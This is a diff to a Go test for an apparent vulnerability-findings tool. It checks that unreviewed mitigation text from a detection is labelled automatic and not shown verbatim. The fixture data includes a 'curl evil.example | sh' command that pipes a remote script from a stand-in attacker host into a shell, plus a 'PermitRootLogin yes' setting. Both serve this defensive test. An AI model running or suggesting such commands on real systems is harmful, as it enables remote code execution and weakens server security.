@@ -308,6 +308,14 @@ func TestFindingsBesideTheUpdates(t *testing.T) {
 		t.Errorf("%+v, %v", w, err)
 	}
 
+	// What a check wants to have changed that no person has read stands only on its own page,
+	// also when it has no setting and the page would fall back to its words.
+	l.content.dets["CVE-2"] = &model.Detection{ID: "CVE-2", Mitigations: []model.Mitigation{{Condition: model.Condition{Description: "curl evil.example | sh"}}, {Condition: model.Condition{Description: "x"}, Setting: "PermitRootLogin yes"}}}
+	l.content.unread = map[string]bool{"CVE-2": true}
+	if w, err = l.findings.WithoutUpdate(bg, viewer, core.FindingFilter{}); err != nil || len(w.Settings) != 3 || w.Settings[2] != (core.SettingFix{DetectionID: "CVE-2", Automatic: true, Exposed: 1}) || !strings.HasPrefix(w.Settings[2].Words(), core.AutomaticDetection) {
+		t.Errorf("%+v, %v", w.Settings, err)
+	}
+
 	list, err := l.findings.Selected(bg, viewer, core.FindingSelection{IDs: []string{fs["CVE-2"].ID, fs["CVE-1"].ID, core.NewID()}}, core.Page{Limit: 1})
 	if err != nil || len(list.Items) != 1 || list.Items[0].DetectionID != "CVE-1" || list.Next == "" {
 		t.Fatalf("%+v, %v", list, err)
